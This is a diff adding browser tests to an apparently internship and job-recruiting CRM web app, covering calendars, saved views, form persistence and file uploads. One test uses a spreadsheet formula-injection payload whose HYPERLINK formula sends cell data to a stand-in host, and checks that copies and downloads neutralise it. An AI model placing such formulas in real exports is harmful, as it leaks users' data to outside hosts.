@@ -1548,4 +1548,268 @@ const flow = (name, hash, run, o = {}) =>
     A.match(await row('Pell River Capital'), /No deadline given/)
     A.doesNotMatch(await row('Stonevale Bank'), /No deadline given/)
   })
+  /* data/openings.json holds a firm, a day and a page, and names no program. */
+  flow('an announced opening of next summer in the US shows only in lists it belongs to', 'programs', async (p) => {
+    const firm = 'Test Firm 8'
+    await p.evaluate((firm) => {
+      App.take({
+        ...App.D,
+        records: [
+          ...App.D.records,
+          { id: 'FIR-908', type: 'firm', values: { Firm: firm, 'Firm type': 'Bulge bracket' } },
+          { id: 'PRG-9801', type: 'program', values: { Firm: firm, 'Program name': 'Analyst', Cycle: 'Full-time 2027', Region: 'US', Status: 'Closed' } },
+          { id: 'PRG-9802', type: 'program', values: { Firm: firm, 'Program name': 'London analyst', Cycle: 'Summer 2027', Region: 'UK', Status: 'Closed' } },
+        ],
+        openings: [{ firm, on: Kit.plus(Kit.today(), 9), url: '' }],
+      })
+    }, firm)
+    const days = async (where) => {
+        await p.evaluate((where) => {
+          App.openList('program', { where, look: 'calendar' })
+          App.S.lists.program.month = Kit.plus(Kit.today(), 9).slice(0, 7)
+          App.render()
+        }, where)
+        await p.waitForSelector('.cal')
+        return p.locator('.cal li.opens').count()
+      },
+      told = async (where) => {
+        await p.evaluate((where) => App.openList('program', { where, look: 'tracker' }), where)
+        await p.waitForSelector('.tracker')
+        return p.locator(`.tracker tbody tr:has-text("${firm}") .pill:has-text("Opens")`).count()
+      },
+      lists = {
+        ours: { Kind: ['Internship'], 'Recruiting region': ['US and Canada'] },
+        season: { Cycle: ['Summer 2028'], 'Program type': ['Summer analyst'] },
+        firm: { Firm: [firm] },
+        type: { 'Firm type': ['Bulge bracket'] },
+        jobs: { Kind: ['Full-time'], 'Recruiting region': ['US and Canada'] },
+        europe: { Kind: ['Internship'], 'Recruiting region': ['Europe'] },
+        other: { Firm: ['Northgate Securities'] },
+      },
+      got = {}
+    for (const [k, where] of Object.entries(lists)) got[k] = await days(where)
+    A.deepEqual(got, { ours: 1, season: 1, firm: 1, type: 1, jobs: 0, europe: 0, other: 0 }, 'the calendar')
+    A.deepEqual([await told(lists.ours), await told(lists.jobs), await told(lists.europe)], [1, 0, 0], 'the tracker')
+    await days(lists.ours)
+    await p.fill('#q', 'northgate')
+    await p.waitForFunction(() => !document.querySelector('.cal li.opens'))
+  })
+  flow('a London program shows the days its firm opened in London, and Compare seasons has them too', 'home', async (p) => {
+    await p.evaluate(() => {
+      const mk = (n, v) => ({ id: 'PRG-96' + n, type: 'program', values: { Firm: 'Test Firm 9', 'Program name': 'Banking analyst ' + n, 'Program type': 'Summer analyst', Status: 'Closed', ...v }, from: {} })
+      App.take({
+        ...App.D,
+        records: [
+          ...App.D.records,
+          { id: 'FIR-909', type: 'firm', values: { Firm: 'Test Firm 9', 'Firm type': 'Bulge bracket' } },
+          mk('01', { Cycle: 'Summer 2027', Region: 'US', 'Opened on': '2026-01-05' }),
+          mk('02', { Cycle: 'Summer 2026', Region: 'US', 'Opened on': '2025-01-15' }),
+          mk('03', { Cycle: 'Summer 2027', Region: 'UK', 'Opened on': '2026-09-01', Deadline: '2026-11-30' }),
+          mk('04', { Cycle: 'Summer 2026', Region: 'UK', 'Opened on': '2025-09-03', Deadline: '2025-11-20' }),
+        ],
+      })
+      App.go('PRG-9603')
+    })
+    const days = async () => (await p.locator('.timing li small').allTextContents()).map((t) => t.replace(/,? ?clos.*/, ''))
+    await p.waitForSelector('.timing')
+    A.deepEqual((await days()).map((t) => /\w{3,9} \d+/.exec(t)[0].slice(0, 5)), ['Sep 1', 'Sep 3'])
+    await p.evaluate(() => App.go('PRG-9601'))
+    await p.waitForSelector('.timing :text("Jan 5")')
+    await p.evaluate(() => App.openList('program', { where: { Kind: ['Internship'], 'Recruiting region': ['Europe'] }, look: 'compare' }))
+    const row = p.locator('.compare tr:has-text("Test Firm 9")')
+    await row.locator(':text("Opened Sep 1")').first().waitFor()
+    A.match(await row.textContent(), /Sep 1, 2026.*Nov 30, 2026.*Sep 3, 2025.*Nov 20, 2025/)
+  })
+  flow('a view saved under a group that has since been split still shows its firms', 'home', async (p) => {
+    const old = { name: 'Funds', where: { 'Firm group': ['Private equity, credit and VC', 'Hedge fund'] } },
+      now = ['Private equity', 'Venture capital', 'Private credit', 'Growth equity or VC, to sort', 'Hedge fund'],
+      of = () => p.evaluate(() => App.S.saved.firm[0].where['Firm group'])
+    await p.evaluate((v) => localStorage.setItem('crm-views', JSON.stringify({ firm: [v] })), old)
+    await p.reload()
+    await p.waitForSelector('#main h1:not([aria-busy] h1)')
+    A.deepEqual(await of(), now)
+    await p.evaluate(() => App.go('firms'))
+    await p.click('[data-do=view][data-name=Funds]')
+    await p.waitForSelector('.viewbar [aria-pressed=true]:has-text("Funds")')
+    A.ok((await p.locator('#main table.grid tbody tr[data-key^=tr]').count()) > 0)
+    /* The same for one that the server kept for the person. */
+    await p.evaluate((v) => {
+      App.D.loaded = false
+      App.take({ ...App.D, mine: { stars: [], views: { firm: [{ ...v, where: { 'Firm group': ['Growth equity', 'Private equity'] } }] } } })
+    }, old)
+    A.deepEqual(await of(), ['Private equity'])
+  })
+  flow('a calendar and a timeline of all programs say which are full-time or in Europe, and a line opens only its own', 'home', async (p) => {
+    const day = await p.evaluate(
+      (l) => {
+        const day = Kit.plus(Kit.today(), 3)
+        App.take({ ...App.D, records: [...App.D.records, ...l.map((r) => ({ ...r, values: { ...r.values, ...(r.id < 'PRG-9003' ? { Deadline: day } : {}) } }))] })
+        App.openList('program', { where: {}, look: 'calendar' })
+        App.S.lists.program.month = day.slice(0, 7)
+        App.render()
+        return day
+      },
+      [
+        program(1, { Firm: 'Stonevale Bank', Cycle: 'Full-time 2027' }),
+        program(2, { Firm: 'Calder Row Partners', Region: 'UK', Cycle: 'Summer 2027' }),
+        program(3, {}),
+        program(4, {}),
+        program(5, { Cycle: 'Full-time 2027' }),
+        program(6, { Region: 'UK' }),
+      ],
+    )
+    const at = (firm) => p.locator(`.cal ol > li:has(time[datetime="${day}"]) ul li`, { hasText: firm }),
+      line = (firm) => p.locator('.lanes li', { hasText: firm }),
+      look = (where, look) => p.evaluate((o) => App.openList('program', o), { where, look })
+    await at('Stonevale Bank').locator('.jobtag:has-text("Full-time")').waitFor()
+    await at('Calder Row Partners').locator('.jobtag:text-is("Europe")').waitFor()
+    await look({}, 'timeline')
+    await line('Stonevale Bank').locator('.jobtag:has-text("Full-time")').first().waitFor()
+    await line('Calder Row Partners').locator('.jobtag:text-is("Europe")').first().waitFor()
+    const pell = line('Pell River Capital').filter({ hasText: 'internships' })
+    A.match(await pell.textContent(), /internships and 1 full-time job.*Some Europe/)
+    /* Among internships in the US nothing has to be said, and the line stands for those alone. */
+    await look(undefined, 'timeline')
+    await pell.waitFor()
+    A.equal(await p.locator('.lanes .jobtag').count(), 0)
+    const n = parseInt(/\d+ internships/.exec(await pell.textContent()))
+    await pell.locator('a').click()
+    await p.waitForSelector('table.grid')
+    A.equal(await p.textContent('#main h1'), 'Internships')
+    A.equal(await p.locator('table.grid tbody tr.child').count(), n)
+  })
+  for (const how of ['a pasted link', 'the page of a saved program'])
+    flow(`${how} that is still being read leaves a form started since alone`, 'home', async (p) => {
+      await p.evaluate(() => {
+        PreviewData.read = () => new Promise((done) => (window.answer = () => done({ title: 'Analyst', text: 'Northgate Securities 2028 Summer Analyst. Apply by January 20, 2027.' })))
+      })
+      if (how === 'a pasted link') await add(p, 'https://northgate.example/jobs/99887-analyst')
+      else {
+        await p.evaluate(() => App.go(App.D.records.find((r) => r.type === 'program' && r.values.Status === 'Opened' && r.values['Application link'] && App.asks(r).length).id))
+        await p.click('[data-do=readposting]')
+      }
+      await p.waitForSelector('.steps.live')
+      await p.waitForFunction(() => window.answer)
+      await p.keyboard.press('Escape')
+      await p.evaluate(() => App.go('questions'))
+      await p.click('.head [data-do=addtype]')
+      await p.fill('#add-question', 'How do you value a company with no profits?')
+      await p.evaluate(() => window.answer())
+      await p.waitForTimeout(100)
+      A.equal(await p.inputValue('#add-question'), 'How do you value a company with no profits?')
+    })
+  flow('a form chosen right after typing stays', 'home', async (p) => {
+    await add(p, 'Calder')
+    await p.waitForSelector('.kinds [data-type=firm]')
+    await p.locator('#addbox').pressSequentially(' Row')
+    await p.evaluate(() => document.querySelector('.kinds [data-type=firm]').click())
+    await p.waitForTimeout(400) // the box is read 0.3 s after the last key
+    A.equal(await p.inputValue('#add-firm'), 'Calder Row')
+  })
+  flow('what is typed stays when the page is drawn again by itself', 'programs', async (p) => {
+    /* A box whose words no screen keeps says so with data-keep. */
+    const stays = async (box, words) => {
+      await p.fill(box, words)
+      await p.evaluate(() => App.hold({ ...App.D, activity: [{ id: 'z' + Math.random(), at: new Date().toISOString(), by: 'you', record: 'PRG-0001', label: 'x', field: 'Notes', value: 'y' }, ...App.D.activity] }))
+      A.equal(await p.inputValue(box), words)
+    }
+    await p.click('#saveview')
+    await stays('#viewname', 'My London list')
+    await p.evaluate(() => App.go('fields'))
+    await p.locator('[data-do=fopen]').first().click()
+    await stays('#termnew', 'Quant trading')
+    await p.evaluate(() => {
+      App.waiting()[0].url = ''
+      App.S.updates.tab = 'wait'
+      App.go('updates')
+    })
+    await p.waitForSelector('[data-form=addlink] input')
+    await stays(`[id="${await p.locator('[data-form=addlink] input').first().getAttribute('id')}"]`, 'https://northgate.example/students/2028')
+  })
+  flow('a key held down answers or skips one blank, not the ones after it', 'blanks', async (p) => {
+    await p.evaluate(() => {
+      const add = PreviewData.add
+      window.sent = 0
+      PreviewData.add = (...a) => (window.sent++, add(...a))
+    })
+    const hold = async (key) => {
+      for (let i = 0; i < 12; i++) {
+        await p.keyboard.down(key)
+        await p.waitForTimeout(30)
+      }
+      await p.keyboard.up(key)
+    }
+    await p.locator('.viewbar [data-name=club]').click()
+    const skipped = () => p.evaluate(() => App.S.blanks.skip.length)
+    for (let i = 0; i < 9 && !(await p.locator('.answers .btn').count()); i++) await p.click('[data-do=bskip]')
+    await hold('1')
+    A.equal(await p.evaluate(() => window.sent), 1)
+    const was = await skipped()
+    await hold('s')
+    A.equal(await skipped(), was + 1)
+  })
+  flow('a window made narrower keeps what is being typed about a record', 'firms', async (p) => {
+    const id = await p.evaluate(() => {
+      const id = App.D.records.find((r) => r.type === 'firm').id
+      App.openRecord(id)
+      App.acts.edit({ dataset: { id, f: 'Notes' } })
+      return id
+    })
+    await p.fill('#edit-notes', 'Half a paragraph')
+    await p.setViewportSize({ width: 1100, height: 800 })
+    await p.waitForFunction((id) => location.hash === '#' + id, id)
+    await p.waitForSelector('#main h1:not([aria-busy] h1)')
+    A.equal(await p.inputValue('#edit-notes'), 'Half a paragraph')
+  })
+  for (const hash of ['%', '100%25%', 'constructor', 'toString-x'])
+    flow(`an address nobody has, #${hash}, opens Home`, hash, async (p) => {
+      A.equal(await p.evaluate(() => App.S.at.name), 'home')
+  })
+  flow('a file that got another name keeps it when the save is tried again', 'home', async (p, { toast, saved }) => {
+    await p.evaluate(() => {
+      const add = PreviewData.add
+      window.up = 0
+      PreviewData.file = async (f) => (window.up++, { name: f.name.replace('.pdf', ' (2).pdf') })
+      PreviewData.add = async () => {
+        PreviewData.add = add
+        throw new Error('The CRM is not answering.')
+      }
+      App.openAdd({ type: 'material', raw: {} })
+    })
+    await p.setInputFiles('#dialog input[data-in=pickfile]', { name: 'Primer.pdf', mimeType: 'application/pdf', buffer: Buffer.from('invented') })
+    await p.fill('#add-title', 'A primer of our own')
+    await p.keyboard.press('Control+Enter')
+    await toast('The CRM is not answering.')
+    await p.keyboard.press('Control+Enter')
+    await p.waitForSelector('.done')
+    A.equal((await saved('material', 'A primer of our own')).values.File, 'Primer (2).pdf')
+    A.equal(await p.evaluate(() => window.up), 1)
+  })
+  flow('more files or rows than fit say how many were read', 'home', async (p) => {
+    await p.evaluate(() => App.openAdd())
+    await p.setInputFiles('#addfiles', Array.from({ length: 53 }, (_, i) => ({ name: `Guide ${i + 1}.pdf`, mimeType: 'application/pdf', buffer: Buffer.from('x') })))
+    await p.waitForSelector('.many .hint:has-text("Only the first 50 were read. Add the other 3 next.")')
+    await p.evaluate(() => App.acts.clearadd())
+    await p.fill('#addbox', ['Question\tTopic', ...Array.from({ length: 204 }, (_, i) => `What is number ${i}?\tValuation`)].join('\n'))
+    await p.waitForSelector('.many .hint:has-text("Only the first 200 were read. Add the other 4 next.")')
+  })
+  flow('rows copied for a sheet start no formula there, as in the download', 'questions', async (p) => {
+    const rows = await p.evaluate(async () => {
+      const mk = (n, q) => ({ id: 'QST-990' + n, type: 'question', values: { Question: q, Topic: 'Valuation' }, from: {} }),
+        out = {}
+      App.take({ ...App.D, records: [mk(1, '=HYPERLINK("https://sheet.example/?"&A1,"Answer")'), mk(2, '-2+3'), mk(3, 'What is a DCF?')] })
+      App.render()
+      Object.defineProperty(navigator, 'clipboard', { value: { writeText: async (t) => (out.copy = t) } })
+      App.acts.copyall()
+      URL.createObjectURL = (b) => ((out.file = b.text()), 'blob:none')
+      HTMLAnchorElement.prototype.click = () => {}
+      PreviewData.preview = false
+      App.acts.download()
+      PreviewData.preview = true
+      return { copy: out.copy.split('\n').slice(1).map((l) => l.split('\t')[0]).sort(), file: await out.file }
+    })
+    A.deepEqual(rows.copy, [`'-2+3`, `'=HYPERLINK("https://sheet.example/?"&A1,"Answer")`, 'What is a DCF?'])
+    A.match(rows.file, /^'-2\+3,/m)
+    A.match(rows.file, /^"'=HYPERLINK/m)
+  })
 })
